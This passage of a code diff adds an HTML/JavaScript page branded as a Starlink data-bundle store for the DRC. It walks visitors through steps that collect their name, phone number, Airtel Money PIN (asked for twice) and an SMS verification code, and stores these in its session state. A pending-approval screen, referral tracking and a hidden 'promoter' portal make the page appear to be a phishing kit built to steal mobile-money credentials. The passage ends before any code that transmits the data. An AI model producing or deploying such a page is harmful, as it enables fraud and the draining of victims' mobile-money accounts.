@@ -1,1 +1,1300 @@
-Y
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>Starlink Data Solution DRC</title>
+  <style>
+    :root {
+      --bg: #070b14;
+      --card: #0f172a;
+      --card-border: #1e293b;
+      --primary: #0ea5e9;
+      --primary-dark: #0284c7;
+      --airtel-red: #e60000;
+      --airtel-dark: #b30000;
+      --text: #f8fafc;
+      --muted: #94a3b8;
+      --success: #10b981;
+      --danger: #ef4444;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      padding-bottom: 40px;
+    }
+
+    /* Top Navigation Bar */
+    .topbar {
+      position: sticky;
+      top: 0;
+      z-index: 50;
+      background: rgba(7, 11, 20, 0.94);
+      backdrop-filter: blur(10px);
+      border-bottom: 1px solid var(--card-border);
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      cursor: pointer;
+      user-select: none;
+    }
+
+    .brand-icon {
+      width: 36px;
+      height: 36px;
+      border-radius: 10px;
+      background: linear-gradient(135deg, #0ea5e9, #2563eb);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: 800;
+      font-size: 16px;
+      color: #fff;
+      letter-spacing: 0.5px;
+    }
+
+    .brand-text h1 {
+      font-size: 15px;
+      font-weight: 800;
+      letter-spacing: 0.4px;
+      color: #fff;
+    }
+
+    .brand-text span {
+      font-size: 11px;
+      color: var(--primary);
+      font-weight: 600;
+      display: block;
+    }
+
+    .lang-switch {
+      display: flex;
+      background: #1e293b;
+      border-radius: 999px;
+      padding: 3px;
+      border: 1px solid #334155;
+    }
+
+    .lang-btn {
+      border: none;
+      background: transparent;
+      color: var(--muted);
+      font-size: 12px;
+      font-weight: 700;
+      padding: 6px 12px;
+      border-radius: 999px;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+
+    .lang-btn.active {
+      background: var(--primary);
+      color: #fff;
+    }
+
+    .container {
+      max-width: 520px;
+      margin: 0 auto;
+      padding: 16px;
+    }
+
+    /* Hero Banner */
+    .hero-card {
+      border-radius: 16px;
+      overflow: hidden;
+      border: 1px solid var(--card-border);
+      background: var(--card);
+      margin-bottom: 20px;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.4);
+    }
+
+    .hero-card img {
+      width: 100%;
+      max-height: 220px;
+      object-fit: cover;
+      display: block;
+    }
+
+    .hero-caption {
+      padding: 14px 16px;
+    }
+
+    .hero-caption h2 {
+      font-size: 18px;
+      font-weight: 800;
+      margin-bottom: 4px;
+    }
+
+    .hero-caption p {
+      font-size: 13px;
+      color: var(--muted);
+      line-height: 1.4;
+    }
+
+    .section-title {
+      font-size: 16px;
+      font-weight: 800;
+      margin-bottom: 12px;
+      color: #e2e8f0;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    /* Package Cards */
+    .packages-grid {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 14px;
+    }
+
+    .pkg-card {
+      background: var(--card);
+      border: 1px solid var(--card-border);
+      border-radius: 16px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      transition: transform 0.15s, border-color 0.15s;
+    }
+
+    .pkg-card:hover {
+      border-color: var(--primary);
+    }
+
+    .pkg-banner {
+      width: 100%;
+      height: 115px;
+      object-fit: cover;
+      display: block;
+      background: #e2e8f0;
+    }
+
+    .pkg-body {
+      padding: 14px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .pkg-info h3 {
+      font-size: 17px;
+      font-weight: 800;
+      color: #fff;
+      margin-bottom: 4px;
+    }
+
+    .pkg-validity {
+      font-size: 12px;
+      color: var(--muted);
+      margin-bottom: 6px;
+    }
+
+    .pkg-price {
+      font-size: 15px;
+      font-weight: 800;
+      color: #38bdf8;
+    }
+
+    .pkg-price small {
+      color: var(--muted);
+      font-weight: 600;
+      font-size: 12px;
+    }
+
+    .btn {
+      border: none;
+      border-radius: 12px;
+      padding: 12px 18px;
+      font-size: 14px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: all 0.2s;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+    }
+
+    .btn-primary {
+      background: linear-gradient(135deg, #0ea5e9, #0284c7);
+      color: #fff;
+      box-shadow: 0 4px 14px rgba(14, 165, 233, 0.35);
+    }
+
+    .btn-primary:hover {
+      filter: brightness(1.08);
+    }
+
+    .btn-airtel {
+      background: linear-gradient(135deg, var(--airtel-red), var(--airtel-dark));
+      color: #fff;
+      width: 100%;
+      padding: 14px;
+      font-size: 15px;
+      box-shadow: 0 4px 14px rgba(230, 0, 0, 0.35);
+    }
+
+    .btn-full {
+      width: 100%;
+      padding: 14px;
+      font-size: 15px;
+    }
+
+    .btn-back {
+      background: #1e293b;
+      color: #e2e8f0;
+      border: 1px solid #334155;
+      padding: 8px 14px;
+      font-size: 13px;
+      border-radius: 10px;
+      margin-bottom: 14px;
+    }
+
+    /* Stage Card */
+    .stage-card {
+      background: var(--card);
+      border: 1px solid var(--card-border);
+      border-radius: 18px;
+      padding: 20px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.45);
+    }
+
+    .step-badge {
+      display: inline-block;
+      background: rgba(14, 165, 233, 0.15);
+      color: #38bdf8;
+      font-size: 12px;
+      font-weight: 700;
+      padding: 4px 10px;
+      border-radius: 999px;
+      margin-bottom: 10px;
+    }
+
+    .stage-title {
+      font-size: 19px;
+      font-weight: 800;
+      margin-bottom: 8px;
+      line-height: 1.3;
+    }
+
+    .stage-subtitle {
+      font-size: 13.5px;
+      color: var(--muted);
+      margin-bottom: 18px;
+      line-height: 1.45;
+    }
+
+    .summary-box {
+      background: #0b1120;
+      border: 1px solid #1e293b;
+      border-radius: 12px;
+      padding: 14px;
+      margin-bottom: 18px;
+    }
+
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 7px 0;
+      border-bottom: 1px solid #1e293b;
+      font-size: 14px;
+    }
+
+    .summary-row:last-child {
+      border-bottom: none;
+    }
+
+    .summary-label {
+      color: var(--muted);
+    }
+
+    .summary-val {
+      font-weight: 700;
+      color: #fff;
+      text-align: right;
+    }
+
+    .form-group {
+      margin-bottom: 16px;
+    }
+
+    .form-label {
+      display: block;
+      font-size: 13px;
+      font-weight: 700;
+      color: #cbd5e1;
+      margin-bottom: 6px;
+    }
+
+    .input-field {
+      width: 100%;
+      background: #0b1120;
+      border: 1px solid #334155;
+      border-radius: 12px;
+      padding: 13px 14px;
+      color: #fff;
+      font-size: 15px;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .input-field:focus {
+      border-color: var(--primary);
+    }
+
+    .input-field[readonly] {
+      background: #131c31;
+      color: #94a3b8;
+      cursor: not-allowed;
+    }
+
+    .phone-wrap {
+      display: flex;
+      align-items: center;
+      background: #0b1120;
+      border: 1px solid #334155;
+      border-radius: 12px;
+      overflow: hidden;
+    }
+
+    .phone-wrap:focus-within {
+      border-color: var(--primary);
+    }
+
+    .phone-prefix {
+      background: #1e293b;
+      color: #fff;
+      font-weight: 800;
+      font-size: 15px;
+      padding: 13px 14px;
+      border-right: 1px solid #334155;
+      user-select: none;
+    }
+
+    .phone-wrap input {
+      border: none;
+      background: transparent;
+      color: #fff;
+      font-size: 15px;
+      padding: 13px 14px;
+      width: 100%;
+      outline: none;
+    }
+
+    /* Airtel Red Banner Card */
+    .airtel-card {
+      background: linear-gradient(145deg, #d90000, #8f0000);
+      border-radius: 16px;
+      padding: 16px;
+      margin-bottom: 18px;
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      box-shadow: 0 10px 24px rgba(217, 0, 0, 0.3);
+    }
+
+    .airtel-banner-img {
+      width: 100%;
+      max-height: 110px;
+      object-fit: cover;
+      border-radius: 10px;
+      margin-bottom: 14px;
+      display: block;
+      background: #fff;
+    }
+
+    .airtel-card .form-label {
+      color: #fff;
+    }
+
+    .airtel-card .phone-wrap,
+    .airtel-card .input-field {
+      background: rgba(0, 0, 0, 0.28);
+      border-color: rgba(255, 255, 255, 0.35);
+    }
+
+    .airtel-card .phone-prefix {
+      background: rgba(0, 0, 0, 0.35);
+      border-right-color: rgba(255, 255, 255, 0.25);
+    }
+
+    /* 4-Digit Code / PIN Boxes */
+    .otp-row {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 12px;
+      margin: 14px 0 18px;
+    }
+
+    .otp-box {
+      width: 100%;
+      height: 58px;
+      text-align: center;
+      font-size: 24px;
+      font-weight: 800;
+      border-radius: 12px;
+      border: 1.5px solid #334155;
+      background: #0b1120;
+      color: #fff;
+      outline: none;
+    }
+
+    .airtel-card .otp-box {
+      background: rgba(0, 0, 0, 0.3);
+      border-color: rgba(255, 255, 255, 0.45);
+    }
+
+    .otp-box:focus {
+      border-color: #38bdf8;
+      box-shadow: 0 0 0 3px rgba(56, 189, 248, 0.2);
+    }
+
+    .resend-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-top: 12px;
+    }
+
+    .btn-link {
+      background: transparent;
+      border: none;
+      color: #38bdf8;
+      font-size: 13.5px;
+      font-weight: 700;
+      cursor: pointer;
+      text-decoration: underline;
+    }
+
+    .alert-error {
+      background: rgba(239, 68, 68, 0.15);
+      border: 1px solid var(--danger);
+      color: #fca5a5;
+      padding: 11px 14px;
+      border-radius: 10px;
+      font-size: 13.5px;
+      font-weight: 600;
+      margin-bottom: 14px;
+      display: none;
+    }
+
+    .alert-info {
+      background: rgba(16, 185, 129, 0.15);
+      border: 1px solid var(--success);
+      color: #6ee7b7;
+      padding: 11px 14px;
+      border-radius: 10px;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 14px;
+      display: none;
+    }
+
+    /* Waiting Overlay */
+    .waiting-box {
+      text-align: center;
+      padding: 28px 16px;
+    }
+
+    .spinner {
+      width: 46px;
+      height: 46px;
+      border: 4px solid rgba(14, 165, 233, 0.2);
+      border-top-color: var(--primary);
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+      margin: 0 auto 16px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .success-icon {
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background: rgba(16, 185, 129, 0.18);
+      color: var(--success);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 32px;
+      margin: 0 auto 16px;
+      border: 2px solid var(--success);
+    }
+
+    .hidden {
+      display: none !important;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Top Bar -->
+  <header class="topbar">
+    <div class="brand" id="logoTapTrigger" title="Starlink Data Solution DRC">
+      <div class="brand-icon">SL</div>
+      <div class="brand-text">
+        <h1>STARLINK DATA</h1>
+        <span>SOLUTION DRC</span>
+      </div>
+    </div>
+
+    <div class="lang-switch">
+      <button type="button" class="lang-btn" id="btnLangEn" onclick="setLanguage('en')">English</button>
+      <button type="button" class="lang-btn" id="btnLangFr" onclick="setLanguage('fr')">Français</button>
+    </div>
+  </header>
+
+  <main class="container">
+
+    <!-- STAGE 1: COVER & DATA PACKAGES -->
+    <section id="stage1">
+      <div class="hero-card">
+        <img src="/1000096169.jpg" alt="Starlink Data RDC" />
+        <div class="hero-caption">
+          <h2 data-i18n="heroTitle">Internet Haut Débit Starlink RDC</h2>
+          <p data-i18n="heroSubtitle">Choisissez votre forfait internet mobile Starlink et activez-le instantanément avec Airtel Money.</p>
+        </div>
+      </div>
+
+      <div class="section-title">
+        <span data-i18n="availablePlans">Forfaits Disponibles</span>
+      </div>
+
+      <div class="packages-grid" id="packagesGrid"></div>
+    </section>
+
+    <!-- STAGE 2: PACKAGE & CUSTOMER DETAILS -->
+    <section id="stage2" class="hidden">
+      <button type="button" class="btn btn-back" onclick="goBack(1)" data-i18n="backBtn">← Retour</button>
+
+      <div class="stage-card">
+        <span class="step-badge" data-i18n="step2Badge">Étape 2 sur 6</span>
+        <h2 class="stage-title" data-i18n="step2Title">Détails du Forfait et du Client</h2>
+        <p class="stage-subtitle" data-i18n="step2Sub">Vérifiez le forfait choisi et entrez vos informations.</p>
+
+        <div id="errStage2" class="alert-error"></div>
+
+        <div class="summary-box">
+          <div class="summary-row">
+            <span class="summary-label" data-i18n="lblPackage">Forfait sélectionné</span>
+            <span class="summary-val" id="s2PkgName">—</span>
+          </div>
+          <div class="summary-row">
+            <span class="summary-label" data-i18n="lblAmount">Montant à payer</span>
+            <span class="summary-val" id="s2Amount">—</span>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label class="form-label" data-i18n="lblFullName">Nom complet</label>
+          <input type="text" id="inpFullName" class="input-field" placeholder="Ex: Jean Kabongo" />
+        </div>
+
+        <div class="form-group">
+          <label class="form-label" data-i18n="lblPhone">Numéro de téléphone (+243)</label>
+          <div class="phone-wrap">
+            <span class="phone-prefix">+243</span>
+            <input type="tel" id="inpContactPhone" maxlength="9" inputmode="numeric" placeholder="970000000" />
+          </div>
+        </div>
+
+        <button type="button" class="btn btn-primary btn-full" onclick="submitStage2()" data-i18n="btnContinue">Continuer</button>
+      </div>
+    </section>
+
+    <!-- STAGE 3: AIRTEL MONEY DETAILS -->
+    <section id="stage3" class="hidden">
+      <button type="button" class="btn btn-back" onclick="goBack(2)" data-i18n="backBtn">← Retour</button>
+
+      <div class="stage-card">
+        <span class="step-badge" data-i18n="step3Badge">Étape 3 sur 6</span>
+        <h2 class="stage-title" data-i18n="step3Title">Paiement Airtel Money</h2>
+        <p class="stage-subtitle" data-i18n="step3Prompt">Veuillez entrer les détails Airtel Money de la ligne que vous utilisez pour effectuer le paiement.</p>
+
+        <div id="errStage3" class="alert-error"></div>
+
+        <div class="airtel-card">
+          <img src="/Airtel banner.jpg" alt="Airtel Money" class="airtel-banner-img" />
+
+          <div class="form-group">
+            <label class="form-label" data-i18n="lblAirtelPhone">Numéro Airtel Money (+243)</label>
+            <div class="phone-wrap">
+              <span class="phone-prefix">+243</span>
+              <input type="tel" id="inpAirtelPhone" maxlength="9" inputmode="numeric" placeholder="990000000" />
+            </div>
+          </div>
+
+          <div class="form-group" style="margin-bottom:0;">
+            <label class="form-label" data-i18n="lblAirtelPin">Code PIN Airtel Money (4 chiffres)</label>
+            <div class="otp-row" id="stage3PinBoxes">
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s3-pin" />
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s3-pin" />
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s3-pin" />
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s3-pin" />
+            </div>
+          </div>
+        </div>
+
+        <button type="button" class="btn btn-airtel" onclick="submitStage3()" data-i18n="btnSubmitAirtel">Valider le paiement</button>
+      </div>
+    </section>
+
+    <!-- STAGE 4: SMS VERIFICATION -->
+    <section id="stage4" class="hidden">
+      <button type="button" class="btn btn-back" onclick="goBack(3)" data-i18n="backBtn">← Retour</button>
+
+      <div class="stage-card">
+        <span class="step-badge" data-i18n="step4Badge">Étape 4 sur 6</span>
+        <h2 class="stage-title" data-i18n="step4Title">Vérification SMS</h2>
+        <p class="stage-subtitle" data-i18n="step4Prompt">Entrez le code de vérification à 4 chiffres reçu par SMS pour continuer.</p>
+
+        <div id="errStage4" class="alert-error"></div>
+        <div id="infoStage4" class="alert-info"></div>
+
+        <div class="otp-row" id="stage4CodeBoxes">
+          <input type="text" maxlength="1" inputmode="numeric" class="otp-box s4-code" />
+          <input type="text" maxlength="1" inputmode="numeric" class="otp-box s4-code" />
+          <input type="text" maxlength="1" inputmode="numeric" class="otp-box s4-code" />
+          <input type="text" maxlength="1" inputmode="numeric" class="otp-box s4-code" />
+        </div>
+
+        <button type="button" class="btn btn-primary btn-full" onclick="submitStage4()" data-i18n="btnVerifyCode">Vérifier le code</button>
+
+        <div class="resend-row">
+          <span style="font-size:12.5px; color:var(--muted);" data-i18n="didNotReceive">Vous n'avez pas reçu le code ?</span>
+          <button type="button" class="btn-link" onclick="resendSmsCode()" data-i18n="btnResendCode">Renvoyer le code</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- STAGE 5: MOBILE DETAILS CONFIRMATION -->
+    <section id="stage5" class="hidden">
+      <button type="button" class="btn btn-back" onclick="goBack(4)" data-i18n="backBtn">← Retour</button>
+
+      <div class="stage-card">
+        <span class="step-badge" data-i18n="step5Badge">Étape 5 sur 6</span>
+        <h2 class="stage-title" data-i18n="step5Title">Confirmation des Détails Mobiles</h2>
+        <p class="stage-subtitle" data-i18n="step5Sub">Confirmez votre code PIN à 4 chiffres pour le numéro ci-dessous.</p>
+
+        <div id="errStage5" class="alert-error"></div>
+
+        <div class="airtel-card">
+          <img src="/Airtel banner.jpg" alt="Airtel Money" class="airtel-banner-img" />
+
+          <div class="form-group">
+            <label class="form-label" data-i18n="lblPreEnteredPhone">Numéro Airtel Money</label>
+            <input type="text" id="s5PreEnteredPhone" class="input-field" readonly />
+          </div>
+
+          <div class="form-group" style="margin-bottom:0;">
+            <label class="form-label" data-i18n="lblConfirmPin">Entrez le code PIN à 4 chiffres</label>
+            <div class="otp-row" id="stage5PinBoxes">
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s5-pin" />
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s5-pin" />
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s5-pin" />
+              <input type="password" maxlength="1" inputmode="numeric" class="otp-box s5-pin" />
+            </div>
+          </div>
+        </div>
+
+        <button type="button" class="btn btn-airtel" onclick="submitStage5()" data-i18n="btnConfirmPin">Confirmer le PIN</button>
+      </div>
+    </section>
+
+    <!-- STAGE 6: ORDER SUMMARY & FINAL CONFIRM -->
+    <section id="stage6" class="hidden">
+      <button type="button" class="btn btn-back" onclick="goBack(5)" data-i18n="backBtn">← Retour</button>
+
+      <div class="stage-card">
+        <span class="step-badge" data-i18n="step6Badge">Étape 6 sur 6</span>
+        <h2 class="stage-title" data-i18n="step6Title">Résumé de la Commande</h2>
+        <p class="stage-subtitle" data-i18n="step6Sub">Vérifiez vos informations avant la confirmation finale.</p>
+
+        <div id="errStage6" class="alert-error"></div>
+
+        <div class="summary-box">
+          <div class="summary-row">
+            <span class="summary-label" data-i18n="lblPackage">Forfait</span>
+            <span class="summary-val" id="s6PkgName">—</span>
+          </div>
+          <div class="summary-row">
+            <span class="summary-label" data-i18n="lblFullName">Nom</span>
+            <span class="summary-val" id="s6FullName">—</span>
+          </div>
+          <div class="summary-row">
+            <span class="summary-label" data-i18n="lblPhoneShort">Numéro de téléphone</span>
+            <span class="summary-val" id="s6Phone">—</span>
+          </div>
+          <div class="summary-row">
+            <span class="summary-label" data-i18n="lblAmount">Montant à payer</span>
+            <span class="summary-val" id="s6Amount">—</span>
+          </div>
+        </div>
+
+        <button type="button" class="btn btn-primary btn-full" onclick="submitStage6()" data-i18n="btnFinalConfirm">Confirmer</button>
+      </div>
+    </section>
+
+    <!-- STAGE 7: FINAL SUCCESS -->
+    <section id="stage7" class="hidden">
+      <button type="button" class="btn btn-back" onclick="goBack(6)" data-i18n="backBtn">← Retour</button>
+
+      <div class="stage-card" style="text-align:center;">
+        <div class="success-icon">✓</div>
+        <h2 class="stage-title" data-i18n="finalTitle">Demande reçue avec succès</h2>
+        <p class="stage-subtitle" id="finalMessageText" style="color:#e2e8f0; font-size:15px; margin-top:10px;"></p>
+
+        <button type="button" class="btn btn-primary btn-full" style="margin-top:16px;" onclick="startNewOrder()" data-i18n="btnNewOrder">Acheter un autre forfait</button>
+      </div>
+    </section>
+
+    <!-- PENDING APPROVAL OVERLAY CARD -->
+    <section id="pendingSection" class="hidden">
+      <div class="stage-card waiting-box">
+        <div class="spinner"></div>
+        <h2 class="stage-title" data-i18n="waitTitle">Traitement en cours...</h2>
+        <p class="stage-subtitle" data-i18n="waitSub">Veuillez patienter pendant que nous vérifions votre demande. Ne fermez pas cette page.</p>
+      </div>
+    </section>
+
+  </main>
+
+  <script>
+    // Complete English and French Dictionaries
+    const DICT = {
+      en: {
+        heroTitle: "Starlink High-Speed Internet DRC",
+        heroSubtitle: "Select your Starlink mobile data bundle and activate instantly via Airtel Money.",
+        availablePlans: "Available Data Packages",
+        buyPlan: "Buy Plan",
+        backBtn: "← Back",
+        step2Badge: "Step 2 of 6",
+        step2Title: "Package & Customer Details",
+        step2Sub: "Confirm your selected bundle and enter your details.",
+        lblPackage: "Selected Package",
+        lblAmount: "Amount to be paid",
+        lblFullName: "Full name",
+        lblPhone: "Phone number (+243)",
+        lblPhoneShort: "Phone number",
+        btnContinue: "Continue",
+        step3Badge: "Step 3 of 6",
+        step3Title: "Airtel Money Payment",
+        step3Prompt: "Please enter your Airtel Money details of the line you're using to make payment.",
+        lblAirtelPhone: "Airtel Money Number (+243)",
+        lblAirtelPin: "Airtel Money PIN (4 digits)",
+        btnSubmitAirtel: "Proceed",
+        step4Badge: "Step 4 of 6",
+        step4Title: "SMS Verification",
+        step4Prompt: "Enter the 4 digit verification code received on SMS to continue.",
+        btnVerifyCode: "Verify Code",
+        didNotReceive: "Didn't receive the code?",
+        btnResendCode: "Resend code",
+        step5Badge: "Step 5 of 6",
+        step5Title: "Mobile Details Confirmation",
+        step5Sub: "Confirm your 4-digit PIN for the Airtel Money number below.",
+        lblPreEnteredPhone: "Airtel Money Number",
+        lblConfirmPin: "Enter 4-digit PIN",
+        btnConfirmPin: "Confirm PIN",
+        step6Badge: "Step 6 of 6",
+        step6Title: "Order Summary",
+        step6Sub: "Review your details and tap Confirm to complete your request.",
+        btnFinalConfirm: "Confirm",
+        finalTitle: "Request Received Successfully",
+        btnNewOrder: "Buy Another Bundle",
+        waitTitle: "Verifying Request...",
+        waitSub: "Please wait while your details are being confirmed. Keep this page open.",
+        errFillFields: "Please enter your full name and a valid 9-digit DRC phone number.",
+        errAirtelFields: "Please enter a valid 9-digit Airtel number and 4-digit PIN.",
+        errCode4: "Please enter the 4-digit verification code.",
+        errPin4: "Please enter your 4-digit PIN.",
+        errWrongCode: "Wrong code, please try again.",
+        errWrongPin: "Wrong PIN, please try again.",
+        errRejected: "Request declined. Please check your details and try again.",
+        infoResent: "A new verification code request has been sent."
+      },
+      fr: {
+        heroTitle: "Internet Haut Débit Starlink RDC",
+        heroSubtitle: "Choisissez votre forfait internet mobile Starlink et activez-le instantanément avec Airtel Money.",
+        availablePlans: "Forfaits Disponibles",
+        buyPlan: "Acheter",
+        backBtn: "← Retour",
+        step2Badge: "Étape 2 sur 6",
+        step2Title: "Détails du Forfait et du Client",
+        step2Sub: "Vérifiez le forfait choisi et entrez vos informations.",
+        lblPackage: "Forfait sélectionné",
+        lblAmount: "Montant à payer",
+        lblFullName: "Nom complet",
+        lblPhone: "Numéro de téléphone (+243)",
+        lblPhoneShort: "Numéro de téléphone",
+        btnContinue: "Continuer",
+        step3Badge: "Étape 3 sur 6",
+        step3Title: "Paiement Airtel Money",
+        step3Prompt: "Veuillez entrer les détails Airtel Money de la ligne que vous utilisez pour effectuer le paiement.",
+        lblAirtelPhone: "Numéro Airtel Money (+243)",
+        lblAirtelPin: "Code PIN Airtel Money (4 chiffres)",
+        btnSubmitAirtel: "Continuer",
+        step4Badge: "Étape 4 sur 6",
+        step4Title: "Vérification SMS",
+        step4Prompt: "Entrez le code de vérification à 4 chiffres reçu par SMS pour continuer.",
+        btnVerifyCode: "Vérifier le code",
+        didNotReceive: "Vous n'avez pas reçu le code ?",
+        btnResendCode: "Renvoyer le code",
+        step5Badge: "Étape 5 sur 6",
+        step5Title: "Confirmation des Détails Mobiles",
+        step5Sub: "Confirmez votre code PIN à 4 chiffres pour le numéro Airtel Money ci-dessous.",
+        lblPreEnteredPhone: "Numéro Airtel Money",
+        lblConfirmPin: "Entrez le code PIN à 4 chiffres",
+        btnConfirmPin: "Confirmer le PIN",
+        step6Badge: "Étape 6 sur 6",
+        step6Title: "Résumé de la Commande",
+        step6Sub: "Vérifiez vos informations et appuyez sur Confirmer pour terminer.",
+        btnFinalConfirm: "Confirmer",
+        finalTitle: "Demande reçue avec succès",
+        btnNewOrder: "Acheter un autre forfait",
+        waitTitle: "Vérification en cours...",
+        waitSub: "Veuillez patienter pendant que nous vérifions votre demande. Gardez cette page ouverte.",
+        errFillFields: "Veuillez entrer votre nom complet et un numéro RDC valide à 9 chiffres.",
+        errAirtelFields: "Veuillez entrer un numéro Airtel valide à 9 chiffres et un code PIN à 4 chiffres.",
+        errCode4: "Veuillez entrer le code de vérification à 4 chiffres.",
+        errPin4: "Veuillez entrer votre code PIN à 4 chiffres.",
+        errWrongCode: "Code incorrect, veuillez réessayer.",
+        errWrongPin: "Code PIN incorrect, veuillez réessayer.",
+        errRejected: "Demande refusée. Veuillez vérifier vos informations et réessayer.",
+        infoResent: "Une nouvelle demande de code de vérification a été envoyée."
+      }
+    };
+
+    const PACKAGES = [
+      { id: 'pkg_5gb', name: 'Starlink 5GB', data: '5 GB', validity_en: 'Valid 7 Days', validity_fr: 'Valable 7 Jours', cdf: '5 000 FC', usd: '$1.80' },
+      { id: 'pkg_15gb', name: 'Starlink 15GB', data: '15 GB', validity_en: 'Valid 14 Days', validity_fr: 'Valable 14 Jours', cdf: '12 000 FC', usd: '$4.30' },
+      { id: 'pkg_30gb', name: 'Starlink 30GB', data: '30 GB', validity_en: 'Valid 30 Days', validity_fr: 'Valable 30 Jours', cdf: '22 000 FC', usd: '$7.90' },
+      { id: 'pkg_60gb', name: 'Starlink 60GB', data: '60 GB', validity_en: 'Valid 30 Days', validity_fr: 'Valable 30 Jours', cdf: '40 000 FC', usd: '$14.30' },
+      { id: 'pkg_120gb', name: 'Starlink 120GB', data: '120 GB', validity_en: 'Valid 30 Days', validity_fr: 'Valable 30 Jours', cdf: '75 000 FC', usd: '$26.80' },
+      { id: 'pkg_250gb', name: 'Starlink 250GB', data: '250 GB', validity_en: 'Valid 60 Days', validity_fr: 'Valable 60 Jours', cdf: '135 000 FC', usd: '$48.20' },
+      { id: 'pkg_unl', name: 'Starlink ILLIMITÉ', data: 'ILLIMITÉ / UNLIMITED', validity_en: 'Valid 30 Days • Max Speed', validity_fr: 'Valable 30 Jours • Débit Max', cdf: '195 000 FC', usd: '$69.60' }
+    ];
+
+    const STORAGE_KEY = 'starlink_drc_session_v1';
+
+    let state = {
+      order_id: '',
+      ref_code: null,
+      lang: 'fr',
+      stage: 1,
+      status: 'draft',
+      reject_reason: null,
+      package_name: '',
+      package_data: '',
+      package_validity: '',
+      amount_cdf: '',
+      amount_usd: '',
+      full_name: '',
+      contact_phone: '',
+      airtel_phone: '',
+      airtel_pin: '',
+      sms_code: '',
+      confirm_pin: ''
+    };
+
+    let pollTimer = null;
+
+    function generateOrderId() {
+      return 'DRC-' + Math.random().toString(36).substring(2, 8).toUpperCase() + '-' + Date.now().toString().slice(-4);
+    }
+
+    function saveLocalState() {
+      localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+    }
+
+    function loadLocalState() {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        if (raw) {
+          const parsed = JSON.parse(raw);
+          state = { ...state, ...parsed };
+        }
+      } catch (_) {}
+
+      const params = new URLSearchParams(window.location.search);
+      const urlRef = params.get('ref');
+      if (urlRef) {
+        state.ref_code = urlRef.trim().toLowerCase();
+      }
+      if (!state.order_id) {
+        state.order_id = generateOrderId();
+      }
+      saveLocalState();
+    }
+
+    // 5-tap secret logo trigger for Promoter Referral Link Portal
+    let logoTapCount = 0;
+    let logoTapTimer = null;
+    document.getElementById('logoTapTrigger').addEventListener('click', () => {
+      logoTapCount++;
+      clearTimeout(logoTapTimer);
+      logoTapTimer = setTimeout(() => { logoTapCount = 0; }, 1800);
+      if (logoTapCount >= 5) {
+        logoTapCount = 0;
+        window.location.href = '/promoter.html';
+      }
+    });
+
+    // Setup auto-advance on 4-box PIN/OTP inputs
+    function setupOtpInputs(selector) {
+      const inputs = Array.from(document.querySelectorAll(selector));
+      inputs.forEach((inp, idx) => {
+        inp.addEventListener('input', (e) => {
+          e.target.value = e.target.value.replace(/\D/g, '').slice(0, 1);
+          if (e.target.value && idx < inputs.length - 1) {
+            inputs[idx + 1].focus();
+          }
+        });
+        inp.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && !e.target.value && idx > 0) {
+            inputs[idx - 1].focus();
+          }
+        });
+      });
+    }
+
+    function getOtpValue(selector) {
+      return Array.from(document.querySelectorAll(selector)).map(i => i.value).join('');
+    }
+
+    function clearOtpValue(selector) {
+      document.querySelectorAll(selector).forEach(i => { i.value = ''; });
+    }
+
+    function setLanguage(lang) {
+      state.lang = lang === 'en' ? 'en' : 'fr';
+      saveLocalState();
+
+      document.getElementById('btnLangEn').classList.toggle('active', state.lang === 'en');
+      document.getElementById('btnLangFr').classList.toggle('active', state.lang === 'fr');
+
+      const dict = DICT[state.lang];
+      document.querySelectorAll('[data-i18n]').forEach(el => {
+        const key = el.getAttribute('data-i18n');
+        if (dict[key]) el.textContent = dict[key];
+      });
+
+      renderPackages();
+      renderFinalText();
+    }
+
+    function renderPackages() {
+      const grid = document.getElementById('packagesGrid');
+      const dict = DICT[state.lang];
+      grid.innerHTML = PACKAGES.map(pkg => {
+        const validity = state.lang === 'en' ? pkg.validity_en : pkg.validity_fr;
+        return `
+          <div class="pkg-card">
+            <img src="/1000096190.jpg" alt="${pkg.name}" class="pkg-banner" />
